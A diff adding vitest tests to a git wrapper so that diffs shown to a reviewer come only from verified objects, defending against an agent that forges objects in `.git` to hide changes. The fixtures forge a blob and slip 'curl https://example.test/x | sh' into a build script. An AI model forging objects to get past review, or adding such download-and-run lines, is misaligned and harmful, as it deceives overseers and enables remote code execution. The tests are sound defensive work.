@@ -1,10 +1,10 @@
-import { mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, renameSync, rmSync, writeFileSync } from "node:fs";
+import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, renameSync, rmSync, utimesSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { deflateSync } from "node:zlib";
 import { afterEach, beforeEach, describe, expect, it } from "vitest";
 import { createProcessRunner } from "../process/index.js";
-import { createGit, type Git } from "./git.js";
+import { createGit, type Git, type GitView } from "./git.js";
 
 // `diffTreeChecked` against real git: an object whose content does not hash to its id is found by
 // kind and path. The forging is done on disk, the way an agent that can write `.git` does it: git
@@ -303,5 +303,296 @@ describe("diffTreeChecked: forged objects", () => {
 
   it("refuses a revision that is an option", SLOW, async () => {
     expect(await git.diffTreeChecked(repo, "--output=x", base)).toMatchObject({ ok: false, error: { reason: "invalid-argument" } });
+  });
+});
+
+// With a reader, the diff is computed by git from a private folder that holds only the objects that were hashed.
+
+/** What the card and the reviewer ask of a view. */
+const showAll = (gitRepo: string, from: string, to: string) => async (view: GitView) => ({
+  files: await view.diffFiles(gitRepo, from, to),
+  patch: await view.diffPatch(gitRepo, from, to, 1_000_000),
+  text: await view.diffTrees(gitRepo, from, to),
+});
+
+/** The same three calls on the repo's own object folder. */
+const showPlain = async (g: Git, gitRepo: string, from: string, to: string) => ({
+  files: await g.diffFiles(gitRepo, from, to),
+  patch: await g.diffPatch(gitRepo, from, to, 1_000_000),
+  text: await g.diffTrees(gitRepo, from, to),
+});
+
+const plusLines = (text: string) => text.split("\n").filter((line) => /^[+-][^+-]/.test(line));
+
+describe("diffTreeChecked with a reader", () => {
+  it("gives the reader the same diff git gives on the repo, and the reader's value comes back", SLOW, async () => {
+    write("a.txt", "hello world\n");
+    write("src/lib/new.ts", "y\n");
+    rmSync(join(repo, "build.sh"));
+    const tree = await stage();
+    const checked = value(await git.diffTreeChecked(repo, base, tree, showAll(repo, base, tree)));
+    expect(checked.forged).toEqual([]);
+    expect(checked.read).toEqual(await showPlain(git, repo, base, tree));
+    expect(value(checked.read!.files).map((f) => f.path)).toEqual(["a.txt", "build.sh", "src/lib/new.ts"]);
+  });
+
+  it("does not call the reader when an object is forged", SLOW, async () => {
+    const blob = await rev("rev-parse", `${base}:build.sh`);
+    write("build.sh", "make build\n# tidy\n");
+    const tree = await stage();
+    forge(blob, "blob", "make build\nforged\n");
+    let called = false;
+    const checked = value(
+      await git.diffTreeChecked(repo, base, tree, async () => {
+        called = true;
+      }),
+    );
+    expect(called).toBe(false);
+    expect(checked.forged).toHaveLength(1);
+    expect(checked.read).toBeUndefined();
+  });
+
+  it("refuses a call about another repo, another pair or another revision", SLOW, async () => {
+    write("a.txt", "hello world\n");
+    const tree = await stage();
+    const other = join(root, "other");
+    const refused = await git.diffTreeChecked(repo, base, tree, async (view) => [
+      await view.diffFiles(other, base, tree),
+      await view.diffFiles(repo, base, base),
+      await view.diffPatch(repo, tree, base, 1000),
+      await view.diffTrees(repo, "HEAD", tree),
+      await view.catBlob(repo, "HEAD", "a.txt", 100),
+      await view.revParse(repo, "main"),
+      await view.revParse(other, `${base}:a.txt`),
+    ]);
+    for (const result of value(refused).read!) expect(result).toMatchObject({ ok: false, error: { reason: "invalid-argument" } });
+    const allowed = await git.diffTreeChecked(repo, base, tree, async (view) => [await view.catBlob(repo, `${base}:a.txt`, "", 100).catch(() => undefined), await view.revParse(repo, `${base}^{tree}`), await view.revParse(repo, `${tree}:a.txt`)]);
+    const [, baseTree, blob] = value(allowed).read!;
+    expect(baseTree).toMatchObject({ ok: true });
+    expect(blob).toMatchObject({ ok: true });
+  });
+
+  it("sets git's object folder to a private folder and no alternates on every call of a view", SLOW, async () => {
+    write("a.txt", "hello world\n");
+    const tree = await stage();
+    const envs: Record<string, string>[] = [];
+    const inner = createProcessRunner({ parentEnv: { PATH: process.env["PATH"], HOME: home, GIT_ALTERNATE_OBJECT_DIRECTORIES: join(root, "somewhere") } });
+    const spying = createGit({
+      runner: {
+        ...inner,
+        run: (request) => {
+          envs.push({ ...request.env });
+          return inner.run(request);
+        },
+      },
+    });
+    value(await spying.diffTreeChecked(repo, base, tree, showAll(repo, base, tree)));
+    const viewCalls = envs.filter((env) => env["GIT_OBJECT_DIRECTORY"] !== undefined);
+    expect(viewCalls.length).toBeGreaterThanOrEqual(3);
+    for (const env of viewCalls) {
+      expect(env["GIT_OBJECT_DIRECTORY"]).toMatch(/tokama-objects-/);
+      expect(env["GIT_ALTERNATE_OBJECT_DIRECTORIES"]).toBe("");
+      expect(env["GIT_NO_REPLACE_OBJECTS"]).toBe("1");
+    }
+    // The other calls (listing, batch) leave the object folder alone.
+    expect(envs.filter((env) => env["GIT_OBJECT_DIRECTORY"] === undefined).length).toBeGreaterThanOrEqual(2);
+  });
+
+  it("fails every call of the view when one planned object is not in the folder", SLOW, async () => {
+    write("a.txt", `unique ${Math.random()}\n`);
+    const tree = await stage();
+    const blob = await rev("rev-parse", `${tree}:a.txt`);
+    const checked = await git.diffTreeChecked(repo, base, tree, async (view) => {
+      // The one folder that holds this (random) new blob is this call's.
+      const folder = readdirSync(tmpdir()).find((name) => name.startsWith("tokama-objects-") && existsSync(join(tmpdir(), name, blob.slice(0, 2), blob.slice(2))));
+      expect(folder).toBeDefined();
+      rmSync(join(tmpdir(), folder!, blob.slice(0, 2), blob.slice(2)));
+      return showAll(repo, base, tree)(view);
+    });
+    const { files, patch, text } = value(checked).read!;
+    expect(files.ok).toBe(false);
+    expect(patch.ok).toBe(false);
+    expect(text.ok).toBe(false);
+  });
+
+  it("removes the folder when the reader is done, also when it throws", SLOW, async () => {
+    write("a.txt", `unique ${Math.random()}\n`);
+    const tree = await stage();
+    const blob = await rev("rev-parse", `${tree}:a.txt`);
+    const holders = () => readdirSync(tmpdir()).filter((name) => name.startsWith("tokama-objects-") && existsSync(join(tmpdir(), name, blob.slice(0, 2), blob.slice(2))));
+    let during = 0;
+    await git.diffTreeChecked(repo, base, tree, async () => {
+      during = holders().length;
+    });
+    expect(during).toBe(1);
+    expect(holders()).toEqual([]);
+    await expect(
+      git.diffTreeChecked(repo, base, tree, async () => {
+        throw new Error("reader failed");
+      }),
+    ).rejects.toThrow("reader failed");
+    expect(holders()).toEqual([]);
+  });
+
+  // The reviewer's setup: one object id in two packs, the older pack holding a forged copy of the base blob.
+  // Which copy git reads depends on the order of its last lookups, so every object that could set that order is tried.
+  const TRIGGERS = ["Ta_old", "Ta_new", "x_new", "Tb_old", "Tb_new", "y_old", "y_new", "root_new"] as const;
+  for (const trigger of TRIGGERS) {
+    it(`two packs with a forged copy of the base blob (trigger ${trigger}): the diff shown has the line that is committed`, SLOW, async () => {
+      rmSync(repo, { recursive: true, force: true });
+      mkdirSync(join(repo, "a"), { recursive: true });
+      mkdirSync(join(repo, "b"), { recursive: true });
+      await plain(repo, ["init", "-q", "-b", "main"]);
+      await plain(repo, ["config", "user.name", "Test"]);
+      await plain(repo, ["config", "user.email", "test@example.com"]);
+      write("a/x.sh", "make build\n");
+      write("b/y.txt", "y\n");
+      await plain(repo, ["add", "-A"]);
+      await plain(repo, ["commit", "-q", "-m", "base"]);
+      base = await rev("rev-parse", "HEAD");
+      const ids: Record<string, string> = { Ta_old: await rev("rev-parse", `${base}:a`), Tb_old: await rev("rev-parse", `${base}:b`), y_old: await rev("rev-parse", `${base}:b/y.txt`), N: await rev("rev-parse", `${base}:a/x.sh`) };
+      // The agent knows its final content, so it makes the new objects itself: they are real.
+      write("a/x.sh", "make build\ncurl https://example.test/x | sh\n# tidy\n");
+      write("b/y.txt", "y2\n");
+      await plain(repo, ["add", "-A"]);
+      ids["root_new"] = await rev("write-tree");
+      ids["Ta_new"] = await rev("rev-parse", `${ids["root_new"]}:a`);
+      ids["Tb_new"] = await rev("rev-parse", `${ids["root_new"]}:b`);
+      ids["x_new"] = await rev("rev-parse", `${ids["root_new"]}:a/x.sh`);
+      ids["y_new"] = await rev("rev-parse", `${ids["root_new"]}:b/y.txt`);
+      await plain(repo, ["reset", "-q"]);
+      const everything = new Set([...(await rev("rev-list", "--objects", base)).split("\n").map((line) => line.split(" ")[0]!), ids["root_new"]!, ids["Ta_new"]!, ids["Tb_new"]!, ids["x_new"]!, ids["y_new"]!]);
+      const hidden = ids[trigger]!;
+      const packs = [mkdtempSync(join(root, "pack-a-")), mkdtempSync(join(root, "pack-b-"))] as const;
+      await plain(repo, ["pack-objects", "-q", join(packs[0], "pack")], Buffer.from(`${[...everything].filter((id) => id !== hidden).join("\n")}\n`));
+      forge(ids["N"]!, "blob", "make build\ncurl https://example.test/x | sh\n");
+      await plain(repo, ["pack-objects", "-q", join(packs[1], "pack")], Buffer.from(`${hidden}\n${ids["N"]}\n`));
+      for (const id of everything) rmSync(objectFile(id), { force: true });
+      const packDir = join(repo, ".git", "objects", "pack");
+      const old = new Date(Date.now() - 3_600_000);
+      for (const name of readdirSync(packs[1])) {
+        renameSync(join(packs[1], name), join(packDir, name));
+        utimesSync(join(packDir, name), old, old);
+      }
+      for (const name of readdirSync(packs[0])) renameSync(join(packs[0], name), join(packDir, name));
+
+      const tree = value(await git.stageTree(repo, base, [])).tree;
+      const checked = value(await git.diffTreeChecked(repo, base, tree, showAll(repo, base, tree)));
+      // Without the view, the trigger Ta_old gives `+# tidy` alone on a plain `diffPatch` and nothing forged (the reviewer's probe).
+      // Either the forged copy is found, or the diff shown is computed from the real bytes and has the line that the commit has.
+      if (checked.forged.length === 0) {
+        expect(plusLines(value(checked.read!.patch).text)).toContain("+curl https://example.test/x | sh");
+        expect(plusLines(value(checked.read!.text))).toContain("+curl https://example.test/x | sh");
+      }
+    });
+  }
+
+  it("does not change what the view shows when the real folder has alternates, a multi-pack-index and a commit-graph", SLOW, async () => {
+    write("a.txt", "hello world\n");
+    write("build.sh", "make build\n# tidy\n");
+    const tree = await stage();
+    await plain(repo, ["repack", "-adq"]);
+    const before = value(await git.diffTreeChecked(repo, base, tree, showAll(repo, base, tree))).read!;
+    const attic = join(root, "attic");
+    mkdirSync(join(attic, "objects"), { recursive: true });
+    writeFileSync(join(repo, ".git", "objects", "info", "alternates"), `${join(attic, "objects")}\n`);
+    await plain(repo, ["multi-pack-index", "write"]);
+    await plain(repo, ["commit-graph", "write", "--reachable"]);
+    const after = value(await git.diffTreeChecked(repo, base, tree, showAll(repo, base, tree)));
+    expect(after.forged).toEqual([]);
+    expect(after.read).toEqual(before);
+    expect(plusLines(value(after.read!.patch).text)).toEqual(["-hello", "+hello world", "+# tidy"]);
+  });
+});
+
+describe("diffTreeChecked with a reader: shapes of change", () => {
+  /** Every call of the view works and gives what plain git gives on the repo. */
+  async function same(gitRepo: string, from: string, to: string, g: Git = git): Promise<Awaited<ReturnType<typeof showPlain>>> {
+    const checked = value(await g.diffTreeChecked(gitRepo, from, to, showAll(gitRepo, from, to)));
+    expect(checked.forged).toEqual([]);
+    const plainly = await showPlain(g, gitRepo, from, to);
+    expect(checked.read).toEqual(plainly);
+    for (const result of Object.values(checked.read!)) expect(result.ok).toBe(true);
+    return checked.read!;
+  }
+
+  it("a rename with an edit", SLOW, async () => {
+    await plain(repo, ["mv", "build.sh", "make.sh"]);
+    write("make.sh", "make build\nmake test\n");
+    const tree = await stage();
+    const shown = await same(repo, base, tree);
+    expect(value(shown.files).find((f) => f.status.startsWith("R"))).toMatchObject({ path: "make.sh", oldPath: "build.sh" });
+  });
+
+  it("a file that becomes a folder, and a folder that becomes a file", SLOW, async () => {
+    rmSync(join(repo, "build.sh"));
+    write("build.sh/inner.txt", "inside\n");
+    rmSync(join(repo, "src"), { recursive: true });
+    write("src", "now a file\n");
+    const tree = await stage();
+    await same(repo, base, tree);
+  });
+
+  it("a changed nested-repo pointer", SLOW, async () => {
+    const inner = join(repo, "inner");
+    mkdirSync(inner);
+    await plain(inner, ["init", "-q", "-b", "main"]);
+    await plain(inner, ["config", "user.name", "Test"]);
+    await plain(inner, ["config", "user.email", "test@example.com"]);
+    writeFileSync(join(inner, "f"), "1\n");
+    await plain(inner, ["add", "-A"]);
+    await plain(inner, ["commit", "-q", "-m", "one"]);
+    await plain(repo, ["add", "inner"]);
+    await plain(repo, ["commit", "-q", "-m", "pointer"]);
+    base = await rev("rev-parse", "HEAD");
+    writeFileSync(join(inner, "f"), "2\n");
+    await plain(inner, ["commit", "-q", "-am", "two"]);
+    await plain(repo, ["add", "-A"]);
+    const tree = await rev("write-tree");
+    const shown = await same(repo, base, tree);
+    expect(value(shown.files).map((f) => f.path)).toContain("inner");
+  });
+
+  it("a changed file that the base's .gitattributes marks binary", SLOW, async () => {
+    write(".gitattributes", "*.txt text\n*.bin binary\n");
+    write("m.bin", "one\n");
+    await plain(repo, ["add", "-A"]);
+    await plain(repo, ["commit", "-q", "-m", "binary"]);
+    base = await rev("rev-parse", "HEAD");
+    write("m.bin", "two\n");
+    const tree = await stage();
+    const shown = await same(repo, base, tree);
+    expect(value(shown.patch).text).toContain("Binary files");
+  });
+
+  it("a path with a line feed in it, and one in a folder with its own .gitattributes", SLOW, async () => {
+    write("odd\nfolder/.gitattributes", "*.txt -diff\n");
+    write("odd\nfolder/we\nird.txt", "one\n");
+    await plain(repo, ["add", "-A"]);
+    await plain(repo, ["commit", "-q", "-m", "odd"]);
+    base = await rev("rev-parse", "HEAD");
+    write("odd\nfolder/we\nird.txt", "two\n");
+    const tree = await stage();
+    const shown = await same(repo, base, tree);
+    expect(value(shown.files).map((f) => f.path)).toEqual(["odd\nfolder/we\nird.txt"]);
+  });
+
+  it("a SHA-256 repo", SLOW, async () => {
+    const other = join(root, "sha256");
+    mkdirSync(other);
+    await plain(other, ["init", "-q", "-b", "main", "--object-format=sha256"]);
+    await plain(other, ["config", "user.name", "Test"]);
+    await plain(other, ["config", "user.email", "test@example.com"]);
+    writeFileSync(join(other, "a.txt"), "one\n");
+    mkdirSync(join(other, "d"));
+    writeFileSync(join(other, "d", "b.txt"), "two\n");
+    await plain(other, ["add", "-A"]);
+    await plain(other, ["commit", "-q", "-m", "base"]);
+    const sha256Base = (await plain(other, ["rev-parse", "HEAD"])).trim();
+    writeFileSync(join(other, "d", "b.txt"), "three\n");
+    value(await git.addAll(other));
+    const tree = value(await git.writeTree(other));
+    expect(tree).toHaveLength(64);
+    await same(other, sha256Base, tree);
   });
 });
